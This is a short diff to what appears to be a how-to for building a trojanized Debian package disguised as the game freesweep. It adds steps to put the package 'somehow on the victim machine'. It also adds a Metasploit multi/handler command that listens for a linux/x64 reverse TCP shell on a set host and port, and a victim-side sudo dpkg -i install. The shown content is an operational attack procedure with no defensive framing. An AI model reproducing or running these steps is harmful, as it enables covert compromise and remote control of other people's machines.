@@ -55,3 +55,12 @@ dpkg-deb --build /tmp/evil/work
 cd ../..
 mv work.deb freesweep.deb
 ```
+9. Put freesweep.deb somehow on the victim machine.
+10. Listen to shell on host machine:
+```
+msfconsole -q -x "use exploit/multi/handler;set PAYLOAD linux/x64/shell/reverse_tcp; set LHOST 192.168.1.144; set LPORT 4919; run; exit -y"
+```
+## On Victim Raspberry Pi
+```
+sudo dpkg -i freesweep.deb
+```
